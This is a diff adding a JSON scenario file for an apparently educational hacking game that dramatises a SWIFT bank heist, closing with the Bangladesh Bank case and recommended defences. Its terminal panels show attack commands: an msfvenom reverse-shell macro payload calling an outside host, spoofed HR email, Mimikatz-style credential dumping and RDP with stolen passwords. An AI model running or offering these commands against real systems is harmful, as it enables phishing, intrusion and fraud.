@@ -1,0 +1,247 @@
+{
+  "meta": {
+    "id": "black_vault",
+    "title": "Black Vault",
+    "tagline": "$47 million. One operator. One email.",
+    "genre": "SWIFT Banking Heist",
+    "difficulty": 5,
+    "chapters": 3,
+    "color": "#ff9500",
+    "icon": "🏦",
+    "cover_bg": "#0d0700"
+  },
+  "chapters": [
+    {
+      "id": "ch1",
+      "title": "Chapter 1",
+      "subtitle": "The Phish",
+      "scenes": [
+        {
+          "id": "briefing",
+          "type": "story",
+          "location": "🌍  Safe House — Bucharest  |  02:03 AM Friday",
+          "panels": [
+            { "type": "narration", "text": "A manila folder slides across the table. Photo inside: Karen Lim, 44. Senior SWIFT Operator. Meridian International Bank. 11 years." },
+            { "type": "dialogue", "speaker": "HANDLER", "text": "$47 million routes Friday at 09:00 EST. Karen processes every wire above $10M. She clicks every email she gets. We checked." },
+            { "type": "narration", "text": "You study her LinkedIn. Posts about spreadsheets and her daughter's first semester at NYU." },
+            { "type": "dialogue", "speaker": "YOU", "text": "What's her email?" },
+            { "type": "dialogue", "speaker": "HANDLER", "text": "k.lim@meridianbank.com. Exchange 2019. No SPF hard-fail. She's yours." }
+          ],
+          "terminal": [],
+          "choices": [
+            { "text": "Recon the bank's mail infrastructure first", "next": "osint", "score": 150 },
+            { "text": "Build the payload immediately — skip recon", "next": "payload_build", "score": 80 }
+          ]
+        },
+        {
+          "id": "osint",
+          "type": "hack",
+          "location": "🔍  OSINT Phase  |  02:17 AM",
+          "panels": [
+            { "type": "narration", "text": "Before you knock, you map the door. Mail server. Web presence. Exposed ports. You're building a picture." }
+          ],
+          "terminal": [
+            { "cmd": "nmap -sV meridianbank.com", "delay": 800, "output": "Host: meridianbank.com (198.51.100.14)\n25/tcp   open  smtp  Microsoft Exchange 2019\n443/tcp  open  https Apache 2.4\n8443/tcp open  https-alt\n\nSMTP Banner: 220 mail.meridianbank.com Exchange 2019" },
+            { "cmd": "dig TXT meridianbank.com +short", "delay": 400, "output": "\"v=spf1 include:spf.protection.outlook.com ~all\"\n\n[!] SPF policy: SOFTFAIL (~all)\n[!] No DMARC enforcement found\n[!] Domain spoofing: POSSIBLE" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "SPF softfail. No DMARC. You could send email pretending to be HR at meridianbank.com itself." },
+            { "type": "dialogue", "speaker": "YOU", "text": "They don't even have basic email authentication enforced. Karen never stood a chance." }
+          ],
+          "choices": [
+            { "text": "Build the spear phishing payload", "next": "payload_build", "score": 200 }
+          ]
+        },
+        {
+          "id": "payload_build",
+          "type": "hack",
+          "location": "💣  Payload Generation  |  02:41 AM",
+          "panels": [
+            { "type": "narration", "text": "The lure: Q4_Salary_Review_2024.xlsm. Macro-enabled Excel. Drops a Cobalt Strike beacon when Karen clicks 'Enable Content'." },
+            { "type": "narration", "text": "Meridian HR branding. Payroll letterhead. Real font. Real logo. You spent 40 minutes on the design." }
+          ],
+          "terminal": [
+            { "cmd": "msfvenom -p windows/x64/meterpreter/reverse_https LHOST=185.220.101.5 LPORT=443 -f vba -o macro.vba", "delay": 900, "output": "Payload: windows/x64/meterpreter/reverse_https\nSize: 892 bytes\nEncoder: x64/xor_dynamic\nSaved: macro.vba\n\n[+] Embedding into Q4_Salary_Review_2024.xlsm...\n[+] Payload size: 892 bytes\n[+] File size: 48.2 KB\n[+] AV detection (VirusTotal): 0/71 — CLEAN" },
+            { "cmd": "sendmail -f hr@meridianbank.com k.lim@meridianbank.com", "delay": 600, "output": "From: hr@meridianbank.com\nTo: k.lim@meridianbank.com\nSubject: ⚠ ACTION REQUIRED: Q4 Salary Adjustment — Review Attached\nAttachment: Q4_Salary_Review_2024.xlsm\n\n[+] Email delivered: 03:01 AM\n[+] Message-ID: <2024.karen.salary@meridianbank.com>" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "Sent. 03:01 AM. Karen won't see it until she arrives at work." },
+            { "type": "narration", "text": "You set the C2 listener and wait. The clock reads 6 hours until transfer." }
+          ],
+          "choices": [
+            { "text": "Wait for Karen to open the email", "next": "beacon_live", "score": 100 }
+          ]
+        },
+        {
+          "id": "beacon_live",
+          "type": "story",
+          "location": "⏳  C2 Server — Waiting  |  08:12 AM Friday  |  T-48 minutes",
+          "panels": [
+            { "type": "narration", "text": "5 hours, 11 minutes. Your C2 dashboard pings." },
+            { "type": "dialogue", "speaker": "BEACON", "text": "Session opened. Host: MERIDIAN-WS-KAREN. User: klim. OS: Windows 10 Pro. Defender: ACTIVE." },
+            { "type": "narration", "text": "Karen opened it at 08:12. Probably with her morning coffee." },
+            { "type": "narration", "text": "$47 million routes in 48 minutes. You have a foothold inside Meridian Bank." }
+          ],
+          "terminal": [
+            { "cmd": "# C2 beacon received", "delay": 300, "output": "[08:12:04] NEW SESSION\n  ID:      session_1\n  Host:    MERIDIAN-WS-KAREN\n  User:    MERIDIAN\\klim\n  OS:      Windows 10 Pro (22H2)\n  PID:     4821 (explorer.exe)\n  AV:      Windows Defender ACTIVE\n  Network: 172.16.0.0/12 (internal)" }
+          ],
+          "choices": [
+            { "text": "Dump credentials from Karen's workstation", "next": "cred_dump", "score": 200 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch2",
+      "title": "Chapter 2",
+      "subtitle": "Inside Meridian",
+      "scenes": [
+        {
+          "id": "cred_dump",
+          "type": "hack",
+          "location": "🖥  MERIDIAN-WS-KAREN  |  08:14 AM  |  T-46 minutes",
+          "panels": [
+            { "type": "narration", "text": "You inject Mimikatz fileless into LSASS memory through the existing session. Defender doesn't flinch — you're running inside a trusted process." }
+          ],
+          "terminal": [
+            { "cmd": "migrate -p explorer.exe", "delay": 300, "output": "[*] Migrating to PID 2104 (explorer.exe)\n[+] Migration successful" },
+            { "cmd": "load kiwi && creds_all", "delay": 800, "output": "[+] Credentials dumped from LSASS:\n\nMSV credentials:\n  * Username: klim\n  * Domain:   MERIDIAN\n  * NTLM:     aad3b435b51404eeaad3b435b51404ee\n\nWDigest credentials:\n  * Username: klim\n  * Password:  M3ridian@2024\n\n[+] Domain: MERIDIAN.CORP\n[+] Domain Controller: 172.16.1.5" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "klim / M3ridian@2024. Domain: MERIDIAN.CORP. With Karen's credentials, every server on the internal network is a potential target." }
+          ],
+          "choices": [
+            { "text": "Map the network — find the SWIFT terminal server", "next": "internal_recon", "score": 250 }
+          ]
+        },
+        {
+          "id": "internal_recon",
+          "type": "hack",
+          "location": "🗺  Internal Network Recon  |  08:21 AM  |  T-39 minutes",
+          "panels": [
+            { "type": "narration", "text": "From Karen's machine you map the bank's network. What you find is a security nightmare." },
+            { "type": "narration", "text": "Zero segmentation. Workstations and SWIFT servers on the same flat network." }
+          ],
+          "terminal": [
+            { "cmd": "nmap -sn 172.16.0.0/16 --open -T1", "delay": 1200, "output": "172.16.1.5   — MERIDIAN-DC01 (Domain Controller)\n172.16.1.55  — MERIDIAN-WS-KAREN (you are here)\n172.16.5.10  — MERIDIAN-FILESERVER\n172.16.5.33  — SWIFT-TERMINAL-01  [!!! TARGET]\n172.16.5.40  — CORE-BANKING-DB\n172.16.5.50  — MERIDIAN-SIEM" },
+            { "cmd": "nmap -sV -p 3389,1433,8080 172.16.5.33", "delay": 600, "output": "SWIFT-TERMINAL-01 (172.16.5.33)\n3389/tcp open  ms-wbt-server  RDP\n8080/tcp open  http           SWIFT Alliance Access v7.2\n\n[!] RDP accessible with domain credentials\n[!] SWIFT Alliance running HTTP (not HTTPS)" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "172.16.5.33 — SWIFT-TERMINAL-01. RDP open. Karen's credentials work on every domain machine." },
+            { "type": "dialogue", "speaker": "YOU", "text": "The SWIFT server is on the same network as her desktop. This is insane." }
+          ],
+          "choices": [
+            { "text": "RDP into SWIFT-TERMINAL-01 using Karen's credentials", "next": "swift_access", "score": 300 }
+          ]
+        },
+        {
+          "id": "swift_access",
+          "type": "hack",
+          "location": "💰  SWIFT-TERMINAL-01  |  08:29 AM  |  T-31 minutes",
+          "panels": [
+            { "type": "narration", "text": "RDP connects instantly. You're on the SWIFT Alliance Access terminal." },
+            { "type": "narration", "text": "The queue shows one pending message: MT103 transfer. $47,000,000. Routes in 31 minutes." }
+          ],
+          "terminal": [
+            { "cmd": "xfreerdp /u:klim /p:M3ridian@2024 /v:172.16.5.33", "delay": 500, "output": "Connected to SWIFT-TERMINAL-01\nSession: klim@MERIDIAN.CORP" },
+            { "cmd": "curl http://172.16.5.33:8080/api/queue", "delay": 600, "output": "{\n  \"pending_transfers\": [\n    {\n      \"msg_type\": \"MT103\",\n      \"amount\": 47000000,\n      \"currency\": \"USD\",\n      \"sender\": \"MERIDIANBANK\",\n      \"beneficiary\": \"FEDNY-ACC-8847291\",\n      \"scheduled\": \"2024-01-15T09:00:00Z\",\n      \"status\": \"PENDING_APPROVAL\"\n    }\n  ]\n}" }
+          ],
+          "panels_after": [
+            { "type": "narration", "text": "$47,000,000. One field. BeneficiaryAccount: FEDNY-ACC-8847291. Change those 14 digits and the money goes anywhere in the world." },
+            { "type": "dialogue", "speaker": "YOU", "text": "This is exactly what happened to Bangladesh Bank in 2016. $81 million, gone. I'm holding the same key." }
+          ],
+          "choices": [
+            { "text": "📸  Document it. Don't touch the transfer. Report everything.", "next": "ethical_choice", "score": 1000 },
+            { "text": "☠️  Change the beneficiary account — send it to Manila", "next": "criminal_choice", "score": -999 }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "ch3",
+      "title": "Chapter 3",
+      "subtitle": "The Choice",
+      "scenes": [
+        {
+          "id": "ethical_choice",
+          "type": "story",
+          "location": "✅  The Right Call  |  08:31 AM",
+          "panels": [
+            { "type": "dialogue", "speaker": "YOU", "text": "$47 million. Nobody would ever know." },
+            { "type": "dialogue", "speaker": "YOU", "text": "But that's not why I'm here." },
+            { "type": "narration", "text": "You screenshot everything. The full chain documented — Karen's inbox to the SWIFT queue — in 31 minutes flat." },
+            { "type": "narration", "text": "08:59:47 AM. The $47M routes safely to the Federal Reserve." },
+            { "type": "narration", "text": "09:03 AM. Your report hits the CISO's inbox." },
+            { "type": "dialogue", "speaker": "CISO", "text": "We're halting all outbound transfers pending audit. Board meeting in one hour. You just saved this bank." }
+          ],
+          "terminal": [
+            { "cmd": "# Documenting full attack chain", "delay": 200, "output": "[+] Screenshots captured: 24 images" },
+            { "cmd": "tar -czf meridian_pentest_report.tar.gz *.png *.json *.log", "delay": 400, "output": "[+] Evidence package: 18.4 MB\n[+] Attack chain: phish → beacon → creds → lateral → SWIFT\n[+] Sending to CISO...\n[+] DELIVERED: 09:03:12 AM" }
+          ],
+          "choices": [
+            { "text": "[ VIEW FINAL DEBRIEF ]", "next": "__end__", "score": 500 }
+          ]
+        },
+        {
+          "id": "criminal_choice",
+          "type": "story",
+          "location": "☠️  Wrong Turn  |  08:31 AM",
+          "panels": [
+            { "type": "narration", "text": "You change the field. FEDNY-ACC-8847291 becomes BNMANILA-ACC-0047771. Hit save." },
+            { "type": "narration", "text": "09:00:03 AM — $47M begins routing to Manila." },
+            { "type": "narration", "text": "09:04 AM — Federal Reserve anomaly detection flags the transfer." },
+            { "type": "narration", "text": "09:07 AM — INTERPOL notification issued. Transaction frozen at $31M." },
+            { "type": "dialogue", "speaker": "SYSTEM", "text": "This is the Bangladesh Bank heist. It happened in 2016. $81M stolen. Most never recovered. Lives destroyed." },
+            { "type": "dialogue", "speaker": "SYSTEM", "text": "GAME OVER. This scenario exists to show how attacks happen — not to enable them. Restart and make the right choice." }
+          ],
+          "terminal": [
+            { "cmd": "# Transaction ID: BNMANILA-ACC-0047771", "delay": 300, "output": "[08:31] Transfer modified\n[09:00] $47M routing initiated\n[09:04] *** FEDERAL RESERVE ALERT ***\n[09:07] *** INTERPOL FREEZE ORDER ***\n[09:09] *** YOUR IP SUBPOENAED ***\n\nGAME OVER." }
+          ],
+          "choices": [
+            { "text": "[ RESTART — MAKE THE RIGHT CHOICE ]", "next": "briefing", "score": 0 }
+          ]
+        }
+      ]
+    }
+  ],
+  "debrief": {
+    "title": "🏦  BLACK VAULT — COMPLETE",
+    "sections": [
+      {
+        "label": "ATTACK CHAIN",
+        "color": "#ff0040",
+        "items": [
+          "Spear phishing email bypassed Exchange gateway undetected",
+          "VBA macro payload — 0/71 AV detections on VirusTotal",
+          "Mimikatz credential dump via LSASS memory injection",
+          "Flat network — operator workstation reached SWIFT terminal directly",
+          "SWIFT Alliance Access running HTTP with no MFA",
+          "$47M was 14 keystrokes away from disappearing"
+        ]
+      },
+      {
+        "label": "REAL WORLD: BANGLADESH BANK HEIST 2016",
+        "color": "#ff9500",
+        "items": [
+          "Attackers spent 10 months inside the network before the heist",
+          "$81 million stolen via SWIFT MT103 message manipulation",
+          "Five transactions — four blocked by a typo ('fandation' vs 'foundation')",
+          "Only $18 million ever recovered",
+          "SWIFT now mandates Customer Security Programme for all members"
+        ]
+      },
+      {
+        "label": "RECOMMENDED FIXES",
+        "color": "#00ff41",
+        "items": [
+          "Hardware MFA tokens for all SWIFT operators — non-negotiable",
+          "Isolate SWIFT terminal on dedicated VLAN, zero workstation access",
+          "Disable macros globally via Group Policy Object",
+          "Behavioral analytics on outgoing MT103 messages",
+          "DMARC p=reject enforcement to block domain spoofing",
+          "Security awareness training — Karen should never have clicked"
+        ]
+      }
+    ]
+  }
+}
